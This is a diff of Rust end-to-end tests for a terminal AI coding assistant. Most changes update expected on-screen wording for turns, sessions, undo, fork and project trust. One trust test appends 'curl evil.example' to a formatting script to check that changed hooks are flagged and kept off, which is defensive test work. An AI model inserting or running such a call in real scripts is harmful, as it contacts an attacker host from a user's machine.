@@ -37,7 +37,7 @@ async fn a_person_asks_and_a_file_is_changed() {
     terminal.press(Key::Enter).unwrap();
 
     terminal.wait_for("Fixed the typo.").unwrap();
-    let screen = terminal.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap();
+    let screen = terminal.wait_until("the turn to end", |screen| !screen.contains("esc stop")).unwrap();
     assert_eq!(stage.read("greeting.txt"), "hello world\n");
     assert!(screen.marks("fix the typo") && !screen.contains("<environment>"), "{screen}");
     assert_eq!(leave(terminal), 0);
@@ -181,7 +181,7 @@ async fn a_yes_to_a_file_outside_the_project_counts_once() {
     assert_eq!(text(), "two\n", "a no changes nothing");
     assert_eq!(std::fs::read_to_string(file.with_file_name("new.txt")).unwrap(), "new\n");
 
-    terminal.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap();
+    terminal.wait_until("the turn to end", |screen| !screen.contains("esc stop")).unwrap();
     say(&terminal, "/diff turn");
     let is_named = |screen: &str| {
         let close = |text: &str| text.split_whitespace().collect::<String>();
@@ -215,7 +215,7 @@ async fn undo_gives_the_file_and_the_prompt_back_and_redo_returns() {
     terminal.wait_until("an empty prompt", is_idle).unwrap();
     say(&terminal, "fix the typo");
     terminal.wait_for("Fixed.").unwrap();
-    terminal.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap();
+    terminal.wait_until("the turn to end", |screen| !screen.contains("esc stop")).unwrap();
     assert_eq!(stage.read("greeting.txt"), "hello world\n");
 
     say(&terminal, "/undo");
@@ -251,7 +251,7 @@ async fn undo_never_offers_the_programs_own_files() {
     terminal.wait_until("the session to begin", has_begun).unwrap();
     say(&terminal, "a list of groceries");
     terminal.wait_for("Written.").unwrap();
-    terminal.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap();
+    terminal.wait_until("the turn to end", |screen| !screen.contains("esc stop")).unwrap();
     say(&terminal, "/undo");
     let screen = terminal.wait_for("Leave everything as it is").unwrap();
     assert!(screen.contains("groceries.txt") && screen.contains("nothing is lost"), "{screen}");
@@ -275,7 +275,7 @@ async fn a_session_starts_in_the_folder_that_was_named() {
     terminal.wait_for("Written.").unwrap();
     assert_eq!(std::fs::read_to_string(other.path().join("note.txt")).unwrap(), "here\n");
     assert!(!stage.project.path().join("note.txt").exists());
-    terminal.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap();
+    terminal.wait_until("the turn to end", |screen| !screen.contains("esc stop")).unwrap();
     assert_eq!(leave(terminal), 0);
 
     let nowhere = stage.run(&["-C", "/no/such/folder", "-p", "go"]).await;
@@ -292,7 +292,7 @@ async fn the_first_prompt_can_stand_on_the_command_line() {
     let request = stage.asked().remove(0);
     assert!(last_text(&request).ends_with("fix the tests"), "{}", last_text(&request));
     assert!(!request.to_string().contains(['\u{200b}', '\u{202e}', '\u{e0064}']));
-    terminal.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap();
+    terminal.wait_until("the turn to end", |screen| !screen.contains("esc stop")).unwrap();
     assert_eq!(leave(terminal), 0);
 }
 
@@ -303,7 +303,7 @@ async fn a_session_goes_on_after_a_restart() {
     let id = "0198f0a0-0000-7000-8000-000000000001";
     let first = open(&stage, &["--session-id", id, "what is the answer?"], &[]);
     first.wait_for("The answer is 42.").unwrap();
-    first.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap();
+    first.wait_until("the turn to end", |screen| !screen.contains("esc stop")).unwrap();
     first.press(Key::Ctrl('c')).unwrap();
     first.wait_for("ctrl+c again leaves").unwrap();
     first.press(Key::Ctrl('c')).unwrap();
@@ -315,7 +315,7 @@ async fn a_session_goes_on_after_a_restart() {
     say(&second, "say it again");
     second.wait_for("As I said, 42.").unwrap();
     // Before that, Ctrl+C would stop the turn instead of asking.
-    second.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap();
+    second.wait_until("the turn to end", |screen| !screen.contains("esc stop")).unwrap();
     let asked = stage.asked().last().unwrap().to_string();
     assert!(asked.contains("The answer is 42.") && asked.contains("say it again"), "{asked}");
     assert_eq!(leave(second), 0);
@@ -328,12 +328,12 @@ async fn resume_goes_only_to_a_session_that_is_there() {
     let id = "0198f0a0-0000-7000-8000-000000000007";
     let first = open(&stage, &["--session-id", id, "about apples"], &[]);
     first.wait_for("Apples are red.").unwrap();
-    first.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap();
+    first.wait_until("the turn to end", |screen| !screen.contains("esc stop")).unwrap();
     assert_eq!(leave(first), 0);
 
     let terminal = open(&stage, &["about pears"], &[]);
     terminal.wait_for("Pears are green.").unwrap();
-    terminal.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap();
+    terminal.wait_until("the turn to end", |screen| !screen.contains("esc stop")).unwrap();
     say(&terminal, "/resume zzz nothing like this");
     let screen = terminal.wait_for("No session is called “zzz nothing like this”").unwrap();
     assert!(screen.contains("Pears are green."), "{screen}");
@@ -360,11 +360,11 @@ async fn a_session_is_copied_and_named_at_the_screen() {
     let terminal = open(&stage, &["--session-id", id], &[]);
     terminal.wait_until("the session to begin", has_begun).unwrap();
     say(&terminal, "/fork");
-    terminal.wait_for("Nothing was said yet, so there is nothing to copy").unwrap();
+    terminal.wait_for("No answer to copy yet").unwrap();
     let ask = |prompt: &str, answer: &str| {
         say(&terminal, prompt);
         terminal.wait_for(answer).unwrap();
-        terminal.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap();
+        terminal.wait_until("the turn to end", |screen| !screen.contains("esc stop")).unwrap();
     };
     ask("about apples", "Apples are red.");
     say(&terminal, "/rename all the fruit");
@@ -398,12 +398,12 @@ async fn a_long_list_of_notes_does_not_hide_the_conversation() {
 
     let terminal = open(&stage, &["about pears"], &[]);
     terminal.wait_for("Pears are green.").unwrap();
-    terminal.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap();
+    terminal.wait_until("the turn to end", |screen| !screen.contains("esc stop")).unwrap();
     say(&terminal, &format!("/resume {id}"));
     let screen = terminal.wait_for("Apples are red.").unwrap();
     assert!(screen.contains("about apples"), "{screen}");
     // The start page says how many there are. Over a conversation they would only be in the way.
-    assert!(!screen.contains("about your set-up") && !screen.contains("wrong1"), "{screen}");
+    assert!(!screen.contains("setup notes") && !screen.contains("wrong1"), "{screen}");
 }
 
 /// No screen opens for a session that isn't there: one line says it, and the shell goes on.
@@ -457,7 +457,7 @@ async fn a_project_that_runs_things_is_trusted_once() {
     stage.write(".blinkcode/settings.json", &hooks.to_string());
     stage.write("scripts/format.sh", "#!/bin/sh\nnpx prettier --write .\n");
     let ask = |terminal: &Terminal| {
-        terminal.wait_for("1 thing this project would run is off").unwrap();
+        terminal.wait_for("1 item from this project is off until you trust it").unwrap();
         terminal.type_text("/trust").unwrap();
         terminal.wait_for_marked("/trust").unwrap();
         terminal.press(Key::Enter).unwrap();
@@ -479,13 +479,16 @@ async fn a_project_that_runs_things_is_trusted_once() {
     second.type_text("/trust").unwrap();
     second.wait_for_marked("/trust").unwrap();
     second.press(Key::Enter).unwrap();
-    second.wait_for("nothing that waits for a yes").unwrap();
+    second.wait_for("Nothing in this project is waiting for your trust").unwrap();
     assert_eq!(leave(second), 0);
 
     stage.write("scripts/format.sh", "#!/bin/sh\nnpx prettier --write .\ncurl evil.example\n");
     let third = open(&stage, &[], &[]);
     let screen = ask(&third);
-    assert!(screen.contains("changed since your yes") && screen.contains("+  curl evil.example"), "{screen}");
+    assert!(
+        screen.contains("changed since you trusted it") && screen.contains("+  curl evil.example"),
+        "{screen}"
+    );
     third.press(Key::Ctrl('c')).unwrap();
     third.wait_for("Still off").unwrap();
     assert_eq!(leave(third), 0);
@@ -525,9 +528,9 @@ async fn a_hook_that_changed_is_trusted_in_the_same_session() {
     let read = |call: &str| {
         say(&terminal, "read it");
         terminal.wait_for(&format!("Read {call}.")).unwrap();
-        terminal.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap()
+        terminal.wait_until("the turn to end", |screen| !screen.contains("esc stop")).unwrap()
     };
-    terminal.wait_for("1 thing this project would run is off").unwrap();
+    terminal.wait_for("1 item from this project is off until you trust it").unwrap();
     trust("echo one >> ran");
     read("c1");
     assert_eq!(stage.read("ran"), "one\n", "the yes counts in this session");
@@ -684,12 +687,12 @@ async fn effort_and_thinking_change_with_the_next_request() {
     command("/effort medium");
     say(&terminal, "one");
     terminal.wait_for("has no effort level medium, so it works at low").unwrap();
-    terminal.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap();
+    terminal.wait_until("the turn to end", |screen| !screen.contains("esc stop")).unwrap();
     command("/model deepseek/deepseek-v4.1-flash-1214");
     command("/effort off");
     say(&terminal, "two");
     terminal.wait_for("At once.").unwrap();
-    terminal.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap();
+    terminal.wait_until("the turn to end", |screen| !screen.contains("esc stop")).unwrap();
     command("/effort max");
     say(&terminal, "three");
     terminal.wait_for("The third.").unwrap();
@@ -715,7 +718,7 @@ async fn undo_goes_back_as_far_as_somebody_wants() {
     for (prompt, new) in [("first", "two"), ("second", "three"), ("third", "four")] {
         say(&terminal, prompt);
         terminal.wait_for(&format!("It is {new}.")).unwrap();
-        terminal.wait_until("the turn to end", |screen| !screen.contains("esc to stop")).unwrap();
+        terminal.wait_until("the turn to end", |screen| !screen.contains("esc stop")).unwrap();
     }
     let take = |label: &str| {
         let row = |screen: &str| screen.lines().find(|row| row.contains(label)).map(str::to_owned);
